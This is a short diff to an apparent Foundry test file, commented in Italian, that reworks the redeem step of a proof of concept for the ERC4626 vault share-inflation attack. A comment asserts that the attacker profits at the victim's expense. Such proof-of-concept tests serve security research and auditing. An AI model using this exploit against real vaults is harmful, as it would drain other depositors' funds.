@@ -57,8 +57,10 @@ contract ERC4626InflationPoC is Test {
         vm.stopPrank();
 
         // 4) l'attaccante riscatta la sua share e si porta via piu di quanto speso
-        vm.prank(attacker);
-        vault.redeem(vault.balanceOf(attacker));
+        vm.startPrank(attacker);
+        uint256 shares = vault.balanceOf(attacker);
+        vault.redeem(shares);
+        vm.stopPrank();
 
         uint256 attackerEnd = token.balanceOf(attacker);
         // INVARIANTE DI PROFITTO: l'attaccante guadagna a spese della vittima
